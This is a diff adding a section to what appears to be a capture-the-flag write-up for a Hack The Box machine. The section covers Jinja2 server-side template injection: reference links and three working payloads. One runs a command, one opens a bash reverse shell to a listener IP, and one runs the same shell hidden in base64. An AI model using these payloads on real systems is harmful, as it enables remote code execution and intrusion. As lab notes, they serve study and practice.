@@ -282,9 +282,20 @@ https://ssa.htb/guide/encrypt
 (一番したから２個めのテキストフォーム)
 
 
+### Server-Side Template Injection (SSTI attack)
+https://kleiber.me/blog/2021/10/31/python-flask-jinja2-ssti-example/
+https://github.com/d4t4s3c/Offensive-Reverse-Shell-Cheat-Sheet#server-side-template-injection
+
+```
+
+{{self.__init__.__globals__.__builtins__.__import__(‘os’).popen(‘id’).read() }}
+
+{{self.__init__.__globals__.__builtins__.__import__(‘os’).popen(‘bash -i >& /dev/tcp/10.10.14.15/4242 0>&1’).read() }}
+
+{{self.__init__.__globals__.__builtins__.__import__(‘os’).popen(‘echo "YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC4xNS80MjQyIDA+JjE=" | base64 -d | bash’).read() }}
 
 
-
+```
 
 
 
